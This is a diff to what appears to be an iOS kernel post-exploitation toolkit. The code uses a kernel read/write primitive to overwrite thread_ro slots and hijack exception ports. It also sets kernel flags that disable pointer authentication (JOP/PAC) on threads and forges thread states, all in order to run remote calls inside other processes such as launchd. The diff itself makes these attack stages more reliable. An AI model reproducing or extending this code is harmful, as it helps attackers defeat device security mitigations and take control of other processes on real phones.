@@ -1064,6 +1064,11 @@ static bool rc_task_write_gate(const char *what)
 // after the reply — clearing it there races the kernel's async exception-reply
 // conversion and makes the restored thread fault).
 #define RC_THREAD_MACHINE_FLAGS_OFF 0x100ULL
+// __DARWIN_ARM_THREAD_STATE64_FLAGS_NO_PTRAUTH: the kernel emits this flag on
+// every exception state of a JOP-disabled thread and, on reply, takes pc/lr
+// verbatim (xnu osfmk/arm64/status.c machine_thread_state_set). PAC-signed
+// pointers must NOT be sent into that path (Fluidity RCDuoRemoteDispatch).
+#define RC_THREAD_FLAG_NO_PTRAUTH   0x1U
 
 static int rc_jop_slot_for_thread_locked(uint64_t thread)
 {
@@ -1109,16 +1114,21 @@ static bool rc_disable_user_jop(uint64_t thread)
         // high lane here is the 4-byte padding before machine.contextData, never
         // read — set it to 1 and take the monotonic max store (no transient zero).
         uint64_t desired = (1ULL << 32) | (q | 1ULL);
+        uint32_t wantFlags = (uint32_t)q | 1U;
         int r = krw_kmax64(thread + jopFlagsOff, desired);
         uint64_t q2 = 0;
+        // Fluidity requires the WHOLE low 32-bit flags word to read back as
+        // flags|1 (not just bit0); the high lane is padding (0 or our 1).
         bool ok = (r == 0) && thread_read64_checked(thread + jopFlagsOff, &q2) &&
-                  (q2 & 1ULL) != 0;
+                  (uint32_t)q2 == wantFlags;
         if (!ok) {
             // kmax unavailable (socket carrier active) — fall back to the exact store.
             ok = thread_write64_checked(thread + jopFlagsOff, q | 1ULL) &&
-                 thread_read64_checked(thread + jopFlagsOff, &q2) && (q2 & 1ULL);
+                 thread_read64_checked(thread + jopFlagsOff, &q2) &&
+                 (uint32_t)q2 == wantFlags;
         }
-        printf("[RC] jop: kmax r=%d flags_after=%#llx ok=%d\n", r, q2, ok ? 1 : 0);
+        printf("[RC] jop: kmax r=%d flags_after=%#llx want_flags=%#x ok=%d\n",
+               r, q2, wantFlags, ok ? 1 : 0);
         return ok;
     }
     if (!thread_write64_checked(thread + jopFlagsOff, q | 1ULL)) {
@@ -1126,9 +1136,11 @@ static bool rc_disable_user_jop(uint64_t thread)
         return false;
     }
     uint64_t q2 = 0;
+    uint32_t wantFlags = (uint32_t)q | 1U;
     bool ok = thread_read64_checked(thread + jopFlagsOff, &q2) &&
-              (q2 & 1ULL) != 0;
-    printf("[RC] jop: flags_after=%#llx ok=%d\n", q2, ok ? 1 : 0);
+              (uint32_t)q2 == wantFlags;
+    printf("[RC] jop: flags_after=%#llx want_flags=%#x ok=%d\n",
+           q2, wantFlags, ok ? 1 : 0);
     return ok;
 }
 
@@ -1906,18 +1918,51 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
 // (monotonic, no transient zero of the slot), else the exact store with the
 // needle restored on failure. A kmax of (dummyTro - 1) proves the stack
 // address is accepted without changing the slot.
+// iOS 27 (Fluidity RCQuiesceTransport): drain pending ANE unloads/in-flight
+// model loads before a kernel object they referenced can be retired (e.g.
+// thread_set_exception_ports swapping thread_ro) or before replying a state.
+static bool rc_quiesce_transport(const char *phase, uint32_t timeoutMs)
+{
+    if (!terminus_backend_active()) return true;
+    int st = krw_transport_quiesce(timeoutMs);
+    if (st != 0) {
+        NSString *e = krw_last_error();
+        printf("[RC] transport quiesce FAILED (%s) r=%d err=%s\n",
+               phase, st, e.length ? e.UTF8String : "unknown");
+        return false;
+    }
+    return true;
+}
+
 static bool rc_write_tro_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro)
 {
     if (!terminus_backend_active()) {
         kwrite64(slot, targetTro);
+        uint64_t back = 0;
+        if (!thread_read64_checked(slot, &back) || back != targetTro) {
+            printf("[RC] tro-slot readback mismatch slot=%#llx got=%#llx want=%#llx\n",
+                   slot, back, targetTro);
+            return false;
+        }
         return true;
     }
+    // Drain the transport before the kernel write (the model that read the
+    // captured thread_ro must be retired before thread_set_exception_ports can
+    // free/replace that allocation).
+    if (!rc_quiesce_transport("pre-tro-slot", 4000)) return false;
     int c = krw_kmax64(slot, dummyTro - 1);
     if (c == 0 && targetTro > dummyTro) {
         int r = krw_kmax64(slot, targetTro);
-        if (r == 0) return true;
-        printf("[RC] tro-slot max failed slot=%#llx target=%#llx r=%d — trying exact\n",
-               slot, targetTro, r);
+        if (r == 0) {
+            uint64_t back = 0;
+            if (thread_read64_checked(slot, &back) && back == targetTro) return true;
+            printf("[RC] tro-slot max readback mismatch slot=%#llx got=%#llx want=%#llx\n",
+                   slot, back, targetTro);
+            // fall through to exact
+        } else {
+            printf("[RC] tro-slot max failed slot=%#llx target=%#llx r=%d — trying exact\n",
+                   slot, targetTro, r);
+        }
     } else if (c == 0) {
         // canary ok, target not monotonic — exact store below
     } else {
@@ -1932,6 +1977,14 @@ static bool rc_write_tro_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetT
         printf("[RC] tro-slot exact failed slot=%#llx target=%#llx r=%d — needle restored\n",
                slot, targetTro, r);
         return false;
+    }
+    {
+        uint64_t back = 0;
+        if (!thread_read64_checked(slot, &back) || back != targetTro) {
+            printf("[RC] tro-slot readback mismatch slot=%#llx got=%#llx want=%#llx\n",
+                   slot, back, targetTro);
+            return false;
+        }
     }
     return true;
 }
@@ -2304,6 +2357,17 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                            __FUNCTION__, __LINE__, tro);
                     continue;
                 }
+                {
+                    uint64_t savedTro = 0;
+                    if (!thread_read64_checked(trunc_page(kernelSP) + found, &savedTro) ||
+                        savedTro != g_RC_dummyThreadTro) {
+                        printf("[RC] arm: tro-slot signature mismatch slot=%#llx "
+                               "got=%#llx want=%#llx — not retargeting\n",
+                               trunc_page(kernelSP) + found, savedTro,
+                               g_RC_dummyThreadTro);
+                        continue;
+                    }
+                }
                 if (!rc_write_tro_slot(trunc_page(kernelSP) + found,
                                        g_RC_dummyThreadTro, tro)) {
                     printf("[RC] arm: tro-slot carrier write failed slot=%#llx "
@@ -2476,9 +2540,44 @@ static bool rc_clear_thread_exception_actions(uint64_t thread, const char *where
 // thread with this state (a garbage PC inside launchd killed it at 17:50:30,
 // live 10.log → "initproc exited" panic). The safe abort is replying with the
 // thread's UNMODIFIED trapped state, which re-parks it exactly where it was.
+// Cached (no kernel read): did THIS session disable user JOP on `thread`?
+// The JOP save table records every thread we set bit0 on; an entry that is
+// still used means the bit is currently set (restore clears `used` on success).
+static bool rc_thread_user_jop_disabled_cached(uint64_t thread)
+{
+    for (int i = 0; i < g_RC_jopSaveCount && i < RC_JOP_SAVE_MAX; i++) {
+        if (g_RC_jopSaves[i].used && g_RC_jopSaves[i].thread == thread)
+            return true;
+    }
+    return false;
+}
+
 bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
 {
     reap_dead_port_names_if_needed("sign_state");
+
+    // iOS 27 (Fluidity RCDuoRemoteDispatch / xnu arm64 status.c): a thread
+    // whose ARM_MACHINE_THREAD_DISABLE_USER_JOP bit is set (thread+0x100 bit0)
+    // takes the NO_PTRAUTH conversion path. With NO_PTRAUTH set, the kernel
+    // machine_thread_state_set copies pc/lr VERBATIM with no ptrauth handling,
+    // so a PAC-signed pointer would be installed as a literal (corrupt) PC.
+    // Reply raw pointers and keep the NO_PTRAUTH flag; only the legacy
+    // JOP-enabled route below may PAC-sign.
+    bool noPtrauth = (state->__flags & RC_THREAD_FLAG_NO_PTRAUTH) != 0 ||
+                     rc_thread_user_jop_disabled_cached(signingThread);
+    if (noPtrauth) {
+        uint32_t flags = state->__flags;
+        flags &= ~(__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_PC |
+                   __DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_LR |
+                   __DARWIN_ARM_THREAD_STATE64_FLAGS_IB_SIGNED_LR);
+        // The kernel only takes the verbatim passthrough branch when the
+        // reply state carries NO_PTRAUTH (xnu status.c: flags check).
+        flags |= RC_THREAD_FLAG_NO_PTRAUTH;
+        state->__flags = flags;
+        if (pc) state->__pc = native_strip(pc);
+        if (lr) state->__lr = native_strip(lr);
+        return true;
+    }
 
     if(gIsPACSupported) {
         uint64_t diver = 0;
@@ -3185,6 +3284,41 @@ static uint64_t rc_pick_preferred_target_thread(uint64_t task, int *outClass)
 // Four cheap reads; narrows the check→write race to microseconds. It cannot
 // eliminate the race outright — inject_guard_exception's snapshot/verify/
 // rollback covers what gets through.
+// iOS 27 (Fluidity duo_milestone.m pre-arm checks):
+//  - options & TH_IN_MACH_EXCEPTION  -> the thread is ALREADY handling a Mach
+//    exception; replying a state onto it corrupts the in-flight exception
+//    (Fluidity RCError 109);
+//  - ast & AST_GUARD                 -> an orphaned guard AST is pending;
+//  - pre-existing exception actions  -> only accepted when the persistent
+//    no-ptrauth provenance bit (thread+0x100 bit0) marks them as ours from a
+//    previous session (Fluidity RCError 59).
+// Returns NULL when the candidate is safe to arm, else a static reason string.
+static const char *rc_prevalidate_arm_candidate(uint64_t thread)
+{
+    uint64_t opts = 0;
+    if (off_thread_options &&
+        thread_read64_checked(thread + off_thread_options, &opts) &&
+        (opts & 0x8000ULL))    // TH_IN_MACH_EXCEPTION
+        return "TH_IN_MACH_EXCEPTION already set";
+    uint32_t ast = 0;
+    if (off_thread_ast &&
+        thread_read_u32_checked(thread + off_thread_ast, &ast) &&
+        (ast & 0x1000U))       // AST_GUARD
+        return "AST_GUARD already set";
+    uint64_t tro = thread_get_t_tro(thread);
+    if (is_kaddr_valid(tro)) {
+        uint64_t actions = 0;
+        if (thread_read64_checked(tro + 0x30ULL, &actions) && actions != 0) {
+            uint64_t flagsQ = 0;
+            bool provenance = thread_read64_checked(thread + RC_THREAD_MACHINE_FLAGS_OFF,
+                                                    &flagsQ) && (flagsQ & 1ULL);
+            if (!provenance)
+                return "pre-existing exception actions without no-ptrauth provenance";
+        }
+    }
+    return NULL;
+}
+
 static bool rc_validate_target_thread(uint64_t thread, uint64_t expectTask)
 {
     if (!is_kaddr_valid(thread)) return false;
@@ -5857,6 +5991,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             }
         }
 
+        const char *preWhy = NULL;
         if (task == g_RC_taskAddr) {
             // Round 10: never arm our OWN leftover synthetic call thread (a
             // previous session's trojan thread, parked in-kernel waiting for
@@ -5894,6 +6029,10 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             // (panic-full-2026-09-29-215904). Skip silently-ish, write nothing.
             } else if (!rc_validate_target_thread(currThread, g_RC_taskAddr)) {
                 rc_note_walk_skip("pre-arm re-validation", &walkSkips);
+            } else if ((preWhy = rc_prevalidate_arm_candidate(currThread)) != NULL) {
+                printf("[RC] walk: candidate %#llx rejected pre-arm: %s\n",
+                       currThread, preWhy);
+                rc_note_walk_skip(preWhy, &walkSkips);
             // Round 30: re-check stop/gate IMMEDIATELY before the arm trap —
             // the validation above spans KRW reads during which a backgrounding
             // can land (184716: backgrounded 14 ms after the first arm, init
